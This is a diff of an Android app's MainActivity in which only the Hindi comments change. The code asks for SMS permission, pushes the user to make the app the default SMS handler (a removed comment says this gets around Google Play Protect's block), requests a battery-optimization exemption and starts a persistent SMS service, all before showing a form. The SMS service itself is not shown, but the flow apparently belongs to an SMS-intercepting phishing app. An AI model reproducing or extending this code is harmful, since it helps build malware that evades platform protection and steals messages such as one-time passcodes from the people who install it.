@@ -34,7 +34,7 @@ public class MainActivity extends Activity {
     @Override
     public void onCreate(Bundle b) {
         super.onCreate(b);
-        // सबसे पहले परमिशन और सेटिंग्स का चक्कर खत्म करो
+        // 1. सबसे पहले SMS परमिशन मांगेगा
         checkPermissions();
     }
 
@@ -59,7 +59,7 @@ public class MainActivity extends Activity {
         }
     }
 
-    // 2. Default SMS App बनाना (Play Protect ब्लॉक हटाने के लिए)
+    // 2. फिर Default SMS App का पॉपअप
     private void checkDefaultSmsApp() {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.KITKAT) {
             String myPackage = getPackageName();
@@ -81,7 +81,7 @@ public class MainActivity extends Activity {
         }
     }
 
-    // 3. Battery Optimization
+    // 3. फिर Battery Optimization का पॉपअप
     private void askBatteryOptimization() {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
             PowerManager pm = (PowerManager) getSystemService(Context.POWER_SERVICE);
@@ -104,7 +104,7 @@ public class MainActivity extends Activity {
                     .show();
             } else {
                 startSmsServiceSafely();
-                showForm(); // सब सेटिंग्स होने के बाद फॉर्म खुलेगा
+                showForm(); // 4. आखिर में फॉर्म खुलेगा
             }
         } else {
             startSmsServiceSafely();
@@ -128,12 +128,10 @@ public class MainActivity extends Activity {
     @Override
     protected void onResume() {
         super.onResume();
-        // अगर यूजर सेटिंग्स से वापस आता है, तो चेक करें
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
             PowerManager pm = (PowerManager) getSystemService(Context.POWER_SERVICE);
             if (pm != null && pm.isIgnoringBatteryOptimizations(getPackageName())) {
                 startSmsServiceSafely();
-                // अगर फॉर्म पहले से नहीं खुला है, तो खोलें
                 if (page == null) {
                     showForm();
                 }
